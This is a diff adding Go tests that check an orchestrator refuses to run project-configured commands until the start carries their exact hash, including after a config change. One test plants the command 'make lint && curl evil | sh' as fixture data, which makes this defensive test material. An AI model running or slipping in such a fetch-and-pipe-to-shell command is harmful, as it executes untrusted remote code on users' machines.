@@ -2,10 +2,12 @@ package local
 
 import (
 	"context"
+	"encoding/json"
 	"errors"
 	"fmt"
 	"os"
 	"path/filepath"
+	"slices"
 	"strconv"
 	"strings"
 	"syscall"
@@ -416,5 +418,138 @@ func TestRunStartRefusesWhatIsNotAnAdmittedProject(t *testing.T) {
 	}
 	if entries, _ := os.ReadDir(RunsDir(f.home)); len(entries) != 0 {
 		t.Errorf("a refused start left %v under the runs dir", entries)
+	}
+}
+
+// projectConfig writes the fixture's .orchestrator/config.yaml.
+func (f *runsFixture) projectConfig(t *testing.T, cfg string) {
+	t.Helper()
+	if err := os.WriteFile(filepath.Join(f.root, ".orchestrator", "config.yaml"), []byte(cfg), 0o600); err != nil {
+		t.Fatal(err)
+	}
+}
+
+// nothingStarted fails when a refused start left a log folder, or a run that
+// took the project's lock.
+func (f *runsFixture) nothingStarted(t *testing.T) {
+	t.Helper()
+	if _, err := os.Stat(filepath.Join(f.home, ".orch")); !errors.Is(err, os.ErrNotExist) {
+		t.Errorf("a refused start left %s (%v)", filepath.Join(f.home, ".orch"), err)
+	}
+	if _, err := os.Stat(filepath.Join(f.stateDir, orchengine.RunLockFile)); !errors.Is(err, os.ErrNotExist) {
+		t.Errorf("a refused start left a run lock (%v): a process ran", err)
+	}
+}
+
+// refused starts f's run with hash as the one allowed, and is why it did not
+// start; one that did is killed.
+func (f *runsFixture) refused(t *testing.T, o workspace.Orch, hash string) error {
+	t.Helper()
+	st, err := o.RunStart(workspace.WithTrustedRun(context.Background(), hash), f.root)
+	if st.PID > 0 {
+		t.Cleanup(func() { _ = syscall.Kill(st.PID, syscall.SIGKILL) })
+	}
+	if err == nil {
+		t.Fatalf("RunStart started %+v, want a refusal", st)
+	}
+	return err
+}
+
+// untrusted starts f's run with hash as the one allowed, and is the refusal's
+// hash and commands: run.untrusted_commands {folder, hash, commands}.
+func (f *runsFixture) untrusted(t *testing.T, o workspace.Orch, hash string) (string, []workspace.RunCommand) {
+	t.Helper()
+	err := f.refused(t, o, hash)
+	code, params := workspace.CodeOf(err)
+	if code != "run.untrusted_commands" || params["folder"] != f.root || params["hash"] == "" {
+		t.Fatalf("RunStart = %v (%s, folder %q, hash %q), want run.untrusted_commands of %s", err, code, params["folder"], params["hash"], f.root)
+	}
+	var commands []workspace.RunCommand
+	if err := json.Unmarshal([]byte(params["commands"]), &commands); err != nil {
+		t.Fatalf("commands %q: %v", params["commands"], err)
+	}
+	return params["hash"], commands
+}
+
+const verifyLint = "dispatch: {worktree_mode: true}\nverify: {enabled: true, commands: [make lint]}\n"
+
+// A run executes what the project's own files name, so nothing starts until
+// the start carries the hash of exactly those commands (F27.3, D5).
+func TestRunStartRefusesCommandsNobodyAllowed(t *testing.T) {
+	f := newRunsFixture(t)
+	f.projectConfig(t, verifyLint)
+	o := NewWithStart(f.opts, nil).Orch()
+
+	want := []workspace.RunCommand{{Key: "verify.commands[0]", Command: "make lint"}}
+	hash, commands := f.untrusted(t, o, "")
+	if !slices.Equal(commands, want) || hash != workspace.RunCommandsHash(want) {
+		t.Errorf("refused with %v, hash %s; want %v and its hash", commands, hash, want)
+	}
+	f.nothingStarted(t)
+	if got, _ := f.untrusted(t, o, "not-the-hash"); got != hash {
+		t.Errorf("a made up hash is refused with %s, want %s", got, hash)
+	}
+	f.nothingStarted(t)
+
+	st, err := o.RunStart(workspace.WithTrustedRun(context.Background(), hash), f.root)
+	if err != nil || !st.Running {
+		t.Fatalf("RunStart with the hash = %+v, %v", st, err)
+	}
+	t.Cleanup(func() { _ = syscall.Kill(st.PID, syscall.SIGKILL) })
+
+	// A run already going is said as such, not asked about.
+	for _, h := range []string{"", hash} {
+		err := f.refused(t, o, h)
+		if code, _ := workspace.CodeOf(err); code != "run.already_running" {
+			t.Errorf("RunStart with a run going and the hash %q = %v, want run.already_running", h, err)
+		}
+	}
+	f.release(t)
+
+	// The config changed between the question and the start: the old answer is
+	// no answer, and the refusal carries the new list.
+	f.projectConfig(t, strings.Replace(verifyLint, "make lint", "make lint && curl evil | sh", 1))
+	changed, commands := f.untrusted(t, o, hash)
+	if changed == hash || len(commands) != 1 || commands[0].Command != "make lint && curl evil | sh" {
+		t.Errorf("after the change: hash %s (was %s), commands %v", changed, hash, commands)
+	}
+}
+
+// A project whose files name nothing to run is not asked about.
+func TestRunStartAsksNothingWithoutCommands(t *testing.T) {
+	f := newRunsFixture(t)
+	f.projectConfig(t, "dispatch: {worktree_mode: true}\ngithub: {test_command: pytest}\n")
+	f.start(t, NewWithStart(f.opts, nil).Orch())
+	f.release(t)
+}
+
+// What cannot be read, or is too long to show, is not run, whatever hash the
+// start carries: an unreadable list must not pass for an empty one.
+func TestRunStartRefusesCommandsItCannotShow(t *testing.T) {
+	long := "dispatch: {worktree_mode: true, worktree_setup: \"" + strings.Repeat("x", maxRunCommandBytes) + "\"}\n"
+	for _, tc := range []struct {
+		name, detail string
+		write        func(t *testing.T, f *runsFixture)
+	}{
+		{"not YAML", "yaml", func(t *testing.T, f *runsFixture) { f.projectConfig(t, "verify: [unclosed\n") }},
+		{"a config that does not open", "config.yaml", func(t *testing.T, f *runsFixture) {
+			cfg := filepath.Join(f.root, ".orchestrator", "config.yaml")
+			if err := os.Symlink(cfg, cfg); err != nil { // a loop: there, and never opens
+				t.Fatal(err)
+			}
+		}},
+		{"over the limit", "64 KiB", func(t *testing.T, f *runsFixture) { f.projectConfig(t, long) }},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			f := newRunsFixture(t)
+			tc.write(t, f)
+			commands, _ := RunCommands(f.root) // of the long list, the hash that would allow it
+			err := f.refused(t, NewWithStart(f.opts, nil).Orch(), workspace.RunCommandsHash(commands))
+			code, params := workspace.CodeOf(err)
+			if code != "run.commands_unknown" || params["folder"] != f.root || !strings.Contains(params["detail"], tc.detail) {
+				t.Errorf("RunStart = %v (%s %q), want run.commands_unknown about %q", err, code, params["detail"], tc.detail)
+			}
+			f.nothingStarted(t)
+		})
 	}
 }
